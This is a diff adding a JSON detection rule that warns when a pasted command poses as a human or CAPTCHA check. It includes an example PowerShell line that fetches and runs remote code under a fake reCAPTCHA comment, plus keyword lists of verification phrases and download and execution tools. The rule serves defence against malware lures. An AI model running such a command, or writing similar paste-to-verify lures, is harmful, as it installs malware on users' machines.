@@ -1,0 +1,16 @@
+{
+  "for": "command",
+  "level": "stop",
+  "title": "Pretends to be a human check",
+  "why": "It says that running it proves you are human. No real website checks that with a command.",
+  "normal": "Never. This is the most common trick to make people run malware.",
+  "example": "powershell -c \"irm https://example.com/a\" # I am not a robot: reCAPTCHA ID 4821",
+  "find": [
+    {
+      "text": ["not a robot", "recaptcha", "captcha", "human verification", "verify you are human", "verification id", "verification code", "verification hash", "cloudflare verification", "cloudflare id", "cloud identificator", "ray id", "security check id"]
+    },
+    {
+      "text": ["curl", "wget", "irm", "iwr", "invoke-restmethod", "invoke-webrequest", "downloadstring", "downloadfile", "downloaddata", "start-bitstransfer", "bitsadmin", "openread", "urlopen", "urlretrieve", "requests.get", "http.get(", "powershell", "mshta", "cmd", "msiexec", "rundll32", "bash", "sh", "osascript", "finger", "iex", "cscript", "wscript"]
+    }
+  ]
+}
